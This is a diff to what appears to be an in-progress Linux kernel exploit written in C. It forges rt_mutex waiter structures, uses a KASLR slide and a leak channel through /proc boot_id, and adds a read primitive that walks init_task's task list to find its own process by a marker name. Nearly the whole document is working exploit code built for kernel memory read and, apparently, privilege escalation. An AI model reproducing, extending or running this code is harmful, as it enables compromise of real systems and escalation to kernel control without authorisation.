@@ -514,6 +514,56 @@ static void slide_capture_stock_bootid(void) {
  * rt_mutex (0xc2f0000 verified zeroed every boot), while a swept mirror
  * walks off the image tail and trylocks unmapped/module memory (run 25:
  * k=4's mirror faulted before the erase). */
+/* ---- read chain: walk init_task.tasks to find our task ---- */
+static uint64_t slide_chain_node, slide_chain_task, slide_chain_next;
+static int slide_chain_phase, slide_chain_done, slide_chain_target;
+static volatile int slide_chain_active;
+static int slide_chain_fires;
+
+#define CHAIN_TASKS_OFF 0x540ULL
+#define CHAIN_COMM_OFF  0x800ULL
+#define CHAIN_COMM_VAL  0x0071337a39786c67ULL /* "glx9z3q" */
+
+static uint64_t slide_chain_addr(void) {
+  return slide_chain_phase == 0 ? slide_chain_node
+                                : slide_chain_task + CHAIN_COMM_OFF;
+}
+
+static uint64_t slide_chain_last;
+static int slide_chain_last_valid, slide_chain_retry;
+
+static void slide_chain_feed(uint64_t v) {
+  int step = slide_chain_phase;
+  if (slide_chain_last_valid && v == slide_chain_last) {
+    if (++slide_chain_retry <= 4) {
+      pr_warning("slide CHAIN miss step=%d retry=%d\n", step,
+                 slide_chain_retry);
+      return;
+    }
+  }
+  slide_chain_retry = 0;
+  slide_chain_last = v;
+  slide_chain_last_valid = 1;
+  if (step == 0) {
+    slide_chain_next = v;
+    slide_chain_task = v - CHAIN_TASKS_OFF;
+    slide_chain_phase = 1;
+  } else {
+    if (v == CHAIN_COMM_VAL) {
+      slide_chain_done = 1;
+      pr_success("slide CHAIN found task=%016llx comm=glx9z3q\n",
+                 (unsigned long long)slide_chain_task);
+    } else {
+      slide_chain_node = slide_chain_next;
+      slide_chain_phase = 0;
+    }
+  }
+  pr_info("slide CHAIN step=%d task=%016llx node=%016llx val=%016llx done=%d\n",
+          step, (unsigned long long)slide_chain_task,
+          (unsigned long long)slide_chain_node, (unsigned long long)v,
+          slide_chain_done);
+}
+
 static void slide_stamp_build(int k) {
   uint64_t sweep = slide_slide + (uint64_t)(int64_t)k * 0x200000ULL;
   /* P = the leak pair the boot_id readback will serve (see
@@ -529,7 +579,7 @@ static void slide_stamp_build(int k) {
   uint64_t leak_p = SLIDE_READ_PAIR_IMAGE + sweep;
   uint64_t bootid_data = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + sweep;
   uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide +
-                   0x1000ULL * (uint64_t)atomic_load(&slide_fire_idx);
+                   0x1000ULL * (uint64_t)(atomic_load(&slide_fire_idx) & 511);
   /* The fake lock page becomes a live rbtree during the walk (step [7]
    * enqueues the waiter into it). W2's *(P+8)=C and step [9]'s
    * wake_up_process(waiter->task) must therefore NOT alias that page:
@@ -647,6 +697,13 @@ static void slide_stamp_build(int k) {
     if (qe) {
       q[0] = (uint64_t)strtoull(qe, NULL, 16);
       q[3] = q[0];
+    }
+    if (slide_chain_active) {
+      uint64_t a = slide_chain_addr();
+      q[0] = a;
+      q[3] = a;
+      q[2] = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide;
+      q[5] = q[2];
     }
     {
       /* GHOSTLOCK_READLIST=a,b,c : fire i reads the address a_i through
@@ -832,7 +889,19 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     }
     int bootid_fd = open("/proc/sys/kernel/random/boot_id",
                          O_RDONLY | O_CLOEXEC);
-    int fires = getenv("GHOSTLOCK_DOUBLE") ? 2 : 1;
+    if (getenv("GHOSTLOCK_CHAIN")) {
+      slide_chain_active = 1;
+      slide_chain_target = (int)getppid();
+      slide_chain_node = SLIDE_INIT_TASK_IMAGE + slide_slide + CHAIN_TASKS_OFF;
+      slide_chain_phase = 0;
+      slide_chain_done = 0;
+      pr_info("slide CHAIN start target=%d init=%016llx\n",
+              slide_chain_target,
+              (unsigned long long)slide_chain_node);
+      slide_chain_fires = 2000;
+    }
+    int fires = slide_chain_fires ? slide_chain_fires
+                                  : (getenv("GHOSTLOCK_DOUBLE") ? 2 : 1);
     {
       const char *rl = getenv("GHOSTLOCK_READLIST");
       if (rl) {
@@ -921,7 +990,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         /* nice 0 would make task->prio (120) equal the *unstamped*
          * waiter's recorded prio, so rt_mutex_adjust_pi() would return
          * early and a missed stamp would look like a clean no-op. */
-        ret = sched_setattr_tid(tid, 5 + f);
+        ret = sched_setattr_tid(tid, 5 + (f & 1));
         saved_errno = errno;
       }
       /* readback BEFORE any other syscall or log write: after a
@@ -954,6 +1023,29 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         if (n > 0) {
           buf[n] = 0;
           pr_info("slide post-fire boot_id=%.40s\n", buf);
+          if (slide_chain_active) {
+            uint8_t rb[16];
+            int nb = 0, hi = -1;
+            for (const char *c = buf; *c && nb < 16; c++) {
+              int v;
+              if (*c >= '0' && *c <= '9') v = *c - '0';
+              else if (*c >= 'a' && *c <= 'f') v = *c - 'a' + 10;
+              else if (*c >= 'A' && *c <= 'F') v = *c - 'A' + 10;
+              else continue;
+              if (hi < 0) { hi = v; }
+              else { rb[nb++] = (uint8_t)((hi << 4) | v); hi = -1; }
+            }
+            if (nb == 16) {
+              uint64_t v0 = 0;
+              for (int i = 0; i < 8; i++) v0 |= (uint64_t)rb[i] << (8 * i);
+              slide_chain_feed(v0);
+            }
+            if (slide_chain_done) {
+              atomic_store(&slide_consume_stop, 1);
+            }
+            stext = 0;
+            goto chain_next_fire;
+          }
           if (slide_stock_bootid_len > 0 &&
               strncmp(buf, slide_stock_bootid,
                       (size_t)slide_stock_bootid_len) == 0) {
@@ -984,10 +1076,11 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
        * still points at the waiter, so any later walk reads these fields;
        * letting the loop re-stamp makes that walk read torn values (the
        * post-fire panics). The waiter thread spins in userspace instead. */
-      if (stext && !getenv("GHOSTLOCK_KEEPGOING")) {
+      if (stext && !getenv("GHOSTLOCK_KEEPGOING") && !slide_chain_active) {
         break;
       }
       usleep(20000);
+    chain_next_fire:;
     }
     if (bootid_fd >= 0) {
       close(bootid_fd);
@@ -1245,6 +1338,8 @@ uint64_t slide_read_stext(void) {
  * waiter (the W1/W2 gadget pair). The boot_id readback happens in the
  * parent after the 15s park window. */
 void slide_child_leak_stext(void) {
+  /* Distinct comm so the read chain only matches the parent task. */
+  prctl(PR_SET_NAME, "glxchild", 0, 0, 0);
   pthread_t waiter;
   pthread_t owner;
   pthread_t consumer;
